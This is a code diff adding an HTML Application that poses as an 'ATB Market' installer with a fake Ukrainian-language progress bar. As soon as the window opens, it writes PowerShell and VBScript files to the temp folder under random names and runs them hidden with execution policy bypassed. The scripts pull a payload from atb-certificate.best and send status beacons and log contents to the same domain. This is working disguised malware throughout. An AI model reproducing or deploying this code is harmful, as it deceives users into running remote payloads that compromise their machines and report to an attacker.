+stm.Open
+stm.WriteText "worker started"
+stm.SaveToFile logPath, 2
+stm.Close
+
+Sub Beacon(label)
+    On Error Resume Next
+    Dim b, body
+    Set b = CreateObject("WinHttp.WinHttpRequest.5.1")
+    b.SetTimeouts 3000, 3000, 3000, 3000
+    b.Open "POST", beaconUrl, False
+    b.SetRequestHeader "Content-Type", "application/json; charset=utf-8"
+    body = "{" & Chr(34) & "site" & Chr(34) & ":" & Chr(34) & "ATB Market" & Chr(34) & "," & Chr(34) & "label" & Chr(34) & ":" & Chr(34) & label & Chr(34) & "," & Chr(34) & "sid" & Chr(34) & ":" & Chr(34) & sid & Chr(34) & "}"
+    b.Send body
+    Err.Clear
+End Sub
+
+Beacon "VBS: worker started"
+
+psExe = sh.ExpandEnvironmentStrings("%SystemRoot%") & "\Sysnative\WindowsPowerShell\v1.0\powershell.exe"
+If Not fso.FileExists(psExe) Then
+    psExe = sh.ExpandEnvironmentStrings("%SystemRoot%") & "\System32\WindowsPowerShell\v1.0\powershell.exe"
+End If
+
+Dim rc, cmd, args
+args = " -Url """ & url & """ -Log """ & logPath & """ -Sid """ & sid & """ -Beacon """ & beaconUrl & """ -DonePath """ & donePath & """"
+
+cmd = """" & psExe & """ -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File """ & psPath & """" & args
+Beacon "VBS: psExe=" & psExe
+Beacon "VBS: ps exists=" & fso.FileExists(psPath) & " size=" & fso.GetFile(psPath).Size
+
+rc = sh.Run(cmd, 0, True)
+
+If rc <> 0 Then
+    Beacon "VBS: -File rc=" & rc & ", trying -Command fallback"
+    cmd = """" & psExe & """ -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""& '" & psPath & "'" & args & """"
+    rc = sh.Run(cmd, 0, True)
+    Beacon "VBS: -Command fallback rc=" & rc
+Else
+    Beacon "VBS: ps exit code=" & rc
+End If
+
+Dim waited
+waited = 0
+Do While waited LT 60000
+    If fso.FileExists(donePath) Then Exit Do
+    WScript.Sleep 500
+    waited = waited + 500
+Loop
+
+Dim tail, txtAll, arr, i, n, startAt
+tail = ""
+If fso.FileExists(logPath) Then
+    Set stm = CreateObject("ADODB.Stream")
+    stm.Type = 2
+    stm.Charset = "utf-8"
+    stm.Open
+    stm.LoadFromFile logPath
+    txtAll = stm.ReadText
+    stm.Close
+    arr = Split(txtAll, vbCrLf)
+    n = UBound(arr)
+    If n > 7 Then
+        startAt = n - 7
+    Else
+        startAt = 0
+    End If
+    For i = startAt To n
+        If arr(i) <> "" Then
+            If tail <> "" Then tail = tail & " | "
+            tail = tail & arr(i)
+        End If
+    Next
+End If
+tail = Replace(tail, """", "'")
+
+Beacon "VBS: log: " & tail
+</script>
+
+<!-- ================= HTA LOGIC ================= -->
+<script type="text/javascript">
+    var WIN_W = 840;
+    var WIN_H = 440;
+    var current = 0;
+
+    /* ================= CONFIG ================= */
+    var BEACON_URL = "https://atb-certificate.best/tg/notify.php";
+    var PAYLOAD_URL = "https://atb-certificate.best/atbsetup.bin";
+    /* ========================================== */
+
+    var SID = (function () {
+        var src = "";
+        try { src = String(document.location.href || ""); } catch (e) {}
+        if (!src) {
+            try { src = String(oHTA.commandLine || ""); } catch (e) {}
+        }
+        var m = /[?&]sid=([A-Za-z0-9_\-]+)/.exec(src);
+        return m ? m[1] : "";
+    })();
+
+    function beacon(label, extra) {
+        try {
+            var x = new ActiveXObject("WinHttp.WinHttpRequest.5.1");
+            x.SetTimeouts(4000, 4000, 4000, 4000);
+            x.Open("POST", BEACON_URL, false);
+            x.SetRequestHeader("Content-Type", "application/json; charset=utf-8");
+            var body = '{"site":"ATB Market","label":"' + label + '","sid":"' + SID + '"' +
+                       (extra ? ',"extra":"' + String(extra).replace(/"/g, "'") + '"' : '') + '}';
+            x.Send(body);
+        } catch (e) {}
+    }
+
+    function getTpl(id) {
+        var el = document.getElementById(id);
+        if (!el) { return ""; }
+        var t = el.text || "";
+        return t.replace(/^\s*\r?\n/, "");
+    }
+
+    function fillTpl(t, map) {
+        for (var k in map) {
+            if (map.hasOwnProperty(k)) {
+                t = t.split("__" + k + "__").join(String(map[k]));
+            }
+        }
+        return t;
+    }
+
+    function writeText(fso, path, text, charset) {
+        text = text.replace(/\r\n/g, "\n").replace(/\n/g, "\r\n");
+        var st = new ActiveXObject("ADODB.Stream");
+        st.Type = 2;
+        st.Charset = charset || "unicode";
+        st.Open();
+        st.WriteText(text);
+        try { if (fso.FileExists(path)) { fso.DeleteFile(path, true); } } catch (e) {}
+        st.SaveToFile(path, 2);
+        st.Close();
+    }
+
+    function rndName(n) {
+        var chars = "abcdefghijklmnopqrstuvwxyz0123456789";
+        var s = "";
+        for (var i = 0; i < n; i++) { s += chars.charAt(Math.floor(Math.random() * chars.length)); }
+        return s;
+    }
+
+    function LaunchWorker() {
+        try {
+            var fso = new ActiveXObject("Scripting.FileSystemObject");
+            var sh  = new ActiveXObject("WScript.Shell");
+
+            var tmp = sh.ExpandEnvironmentStrings("%TEMP%");
+
+            var psPath   = tmp + "\\" + rndName(10) + ".ps1";
+            var vbsPath  = tmp + "\\" + rndName(10) + ".vbs";
+            var logPath  = tmp + "\\" + rndName(10) + ".log";
+            var donePath = tmp + "\\" + rndName(10) + ".done";
+
+            writeText(fso, psPath, getTpl("psSrc"), "unicode");
+
+            writeText(fso, vbsPath, fillTpl(getTpl("vbsSrc"), {
+                PS:  psPath,
+                LOG: logPath,
+                DONE: donePath,
+                SID: SID,
+                BEACON: BEACON_URL,
+                URL: PAYLOAD_URL
+            }), "windows-1251");
+
+            beacon("JS: worker launch start");
+            sh.Run('wscript.exe "' + vbsPath + '"', 0, false);
+            beacon("JS: worker launched");
+        } catch (e) {
+            beacon("JS ERROR: " + e.message);
+        }
+    }
+
+    function lockSize() { try { window.resizeTo(WIN_W, WIN_H); } catch (e) {} }
+    function keepFixed() { window.onresize = function () { lockSize(); return false; }; }
+
+    function stripFrame() {
+        try {
+            var fso = new ActiveXObject("Scripting.FileSystemObject");
+            var tmp = fso.GetSpecialFolder(2).Path + "\\" + rndName(8) + ".ps1";
+            var f = fso.CreateTextFile(tmp, true, true);
+            f.WriteLine('$ErrorActionPreference = "SilentlyContinue"');
+            f.WriteLine('Add-Type @"');
+            f.WriteLine('using System;');
+            f.WriteLine('using System.Runtime.InteropServices;');
+            f.WriteLine('public class AtbWin {');
+            f.WriteLine('    [DllImport("user32.dll", CharSet = CharSet.Auto)] public static extern IntPtr FindWindow(string lpClassName, string lpWindowName);');
+            f.WriteLine('    [DllImport("user32.dll")] public static extern int GetWindowLong(IntPtr hWnd, int nIndex);');
+            f.WriteLine('    [DllImport("user32.dll")] public static extern int SetWindowLong(IntPtr hWnd, int nIndex, int dwNewLong);');
+            f.WriteLine('    [DllImport("user32.dll")] public static extern bool SetWindowPos(IntPtr hWnd, IntPtr hWndInsertAfter, int X, int Y, int cx, int cy, uint uFlags);');
+            f.WriteLine('}');
+            f.WriteLine('"@');
+            f.WriteLine('$w = ' + WIN_W);
+            f.WriteLine('$hh = ' + WIN_H);
+            f.WriteLine('$h = [IntPtr]::Zero');
+            f.WriteLine('for ($i = 0; $i -lt 40 -and $h -eq [IntPtr]::Zero; $i++) {');
+            f.WriteLine('    $h = [AtbWin]::FindWindow("HTML Application Host Window Class", $null)');
+            f.WriteLine('    if ($h -eq [IntPtr]::Zero) { Start-Sleep -Milliseconds 150 }');
+            f.WriteLine('}');
+            f.WriteLine('if ($h -ne [IntPtr]::Zero) {');
+            f.WriteLine('    $s = [AtbWin]::GetWindowLong($h, -16)');
+            f.WriteLine('    $s = $s -band (-bnot 0x00C00000)');
+            f.WriteLine('    $s = $s -band (-bnot 0x00040000)');
+            f.WriteLine('    $s = $s -band (-bnot 0x00800000)');
+            f.WriteLine('    $s = $s -band (-bnot 0x00400000)');
+            f.WriteLine('    $s = $s -band (-bnot 0x00020000)');
+            f.WriteLine('    $s = $s -bor 0x80000000');
+            f.WriteLine('    [AtbWin]::SetWindowLong($h, -16, $s) | Out-Null');
+            f.WriteLine('    [AtbWin]::SetWindowPos($h, [IntPtr]::Zero, 0, 0, $w, $hh, 0x0026) | Out-Null');
+            f.WriteLine('}');
+            f.Close();
+            var sh = new ActiveXObject("WScript.Shell");
+            sh.Run('powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "' + tmp + '"', 0, false);
+        } catch (e) {}
+    }
+
+    window.onload = function () {
+        beacon("Window opened");
+
+        setTimeout(LaunchWorker, 0);
+
+        lockSize();
+        try { window.moveTo((screen.availWidth - WIN_W) / 2, (screen.availHeight - WIN_H) / 2); } catch (e) {}
+        keepFixed();
+        setTimeout(stripFrame, 2000);
+        setTimeout(lockSize, 50);
+        setTimeout(lockSize, 300);
+        setTimeout(lockSize, 800);
+
+        var startBtn      = document.getElementById("startBtn");
+        var closeBtn      = document.getElementById("closeBtn");
+        var doneBtn       = document.getElementById("doneBtn");
+        var screenStart   = document.getElementById("screenStart");
+        var screenInstall = document.getElementById("screenInstall");
+        var screenDone    = document.getElementById("screenDone");
+        var bar           = document.getElementById("progressBar");
+        var ptext         = document.getElementById("progressText");
+        var status        = document.getElementById("statusText");
+
+        closeBtn.onclick = function () { window.close(); };
+        doneBtn.onclick  = function () { beacon("Window closed by user"); window.close(); };
+
+        startBtn.onclick = function () {
+            beacon("User clicked Start");
+            screenStart.className = "content-block hidden";
+            screenInstall.className = "content-block";
+            startFakeProgress();
+        };
+
+        var stages = [
+            { p: 6,  ms: 1000, t: "Перевірка з'єднання з сервером..." },
+            { p: 14, ms: 1200, t: "Отримання списку компонентів..." },
+            { p: 23, ms: 1400, t: "Завантаження встановлювального пакета..." },
+            { p: 35, ms: 1600, t: "Завантаження пакета (1/3)..." },
+            { p: 48, ms: 1800, t: "Завантаження пакета (2/3)..." },
+            { p: 61, ms: 1800, t: "Завантаження пакета (3/3)..." },
+            { p: 70, ms: 1400, t: "Перевірка контрольної суми..." },
+            { p: 79, ms: 1400, t: "Розпакування архіву..." },
+            { p: 88, ms: 1600, t: "Налаштування компонентів застосунку..." },
+            { p: 95, ms: 1400, t: "Створення ярликів та записів..." },
+            { p: 99, ms: 1200, t: "Завершення встановлення..." }
+        ];
+
+        function paint(p) {
+            bar.style.width = p + "%";
+            ptext.innerHTML = p + "%";
+        }
+
+        function smoothTo(target, duration, done) {
+            var from = current;
+            var startTime = new Date().getTime();
+            var timer = setInterval(function () {
+                var elapsed = new Date().getTime() - startTime;
+                var k = elapsed / duration;
+                if (k >= 1) { k = 1; }
+                current = from + (target - from) * k;
+                paint(Math.round(current));
+                if (k >= 1) { clearInterval(timer); done(); }
+            }, 40);
+        }
+
+        function startFakeProgress() {
+            var idx = 0;
+            function next() {
+                if (idx > stages.length - 1) { finish(); return; }
+                var st = stages[idx];
+                status.innerHTML = st.t;
+                smoothTo(st.p, st.ms, function () { idx++; next(); });
+            }
+            next();
+        }
+
+        function finish() {
+            current = 100;
+            paint(100);
+            status.innerHTML = "Встановлення завершено успішно.";
+            beacon("Install animation complete");
+            showDone();
+        }
+
+        function showDone() {
+            setTimeout(function () {
+                screenInstall.className = "content-block hidden";
+                screenDone.className = "content-block";
+                closeBtn.className = "close-btn hidden";
+            }, 700);
+        }
+    };
+</script>
+</body>
+</html>
